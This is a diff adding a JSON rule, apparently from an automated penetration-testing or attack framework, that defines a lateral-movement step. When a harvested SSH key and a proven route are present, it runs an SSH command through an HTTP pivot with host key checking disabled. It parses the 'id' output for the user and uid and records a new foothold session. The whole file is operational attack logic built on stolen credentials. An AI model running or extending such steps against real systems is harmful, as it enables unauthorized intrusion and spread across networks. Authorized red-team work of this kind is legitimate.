@@ -1,0 +1,56 @@
+{
+  "id": "DD-LAT-SSH-EXEC-001",
+  "name": "execute id over SSH with a harvested key",
+  "phase": "lateral",
+  "severity": "critical",
+  "tags": [
+    "lateral",
+    "ssh",
+    "exec"
+  ],
+  "oracle": "the SSH command returns a uid=... identity",
+  "references": [],
+  "when": {
+    "all": [
+      {
+        "fact": "credential.kind",
+        "op": "eq",
+        "value": "ssh_key"
+      },
+      {
+        "fact": "route.proven",
+        "op": "eq",
+        "value": true
+      }
+    ]
+  },
+  "actions": [
+    {
+      "instrument": "dd-http-pivot",
+      "kind": "lateral",
+      "target": "{session.host}",
+      "params": {
+        "path": "{session.path}",
+        "command": "ssh -o StrictHostKeyChecking=no -o BatchMode=yes -o ConnectTimeout=3 {credential.target_host} id",
+        "timeout": 10
+      }
+    }
+  ],
+  "extract": [
+    {
+      "name": "identity",
+      "from": "stdout",
+      "regex": "uid=(?P<uid>\\d+)\\((?P<user>[^)]+)\\)"
+    }
+  ],
+  "emit": {
+    "session": {
+      "user": "{user}",
+      "uid": "{uid}",
+      "privilege": "user",
+      "transport": "ssh",
+      "path": "/"
+    }
+  },
+  "node": "lateral"
+}
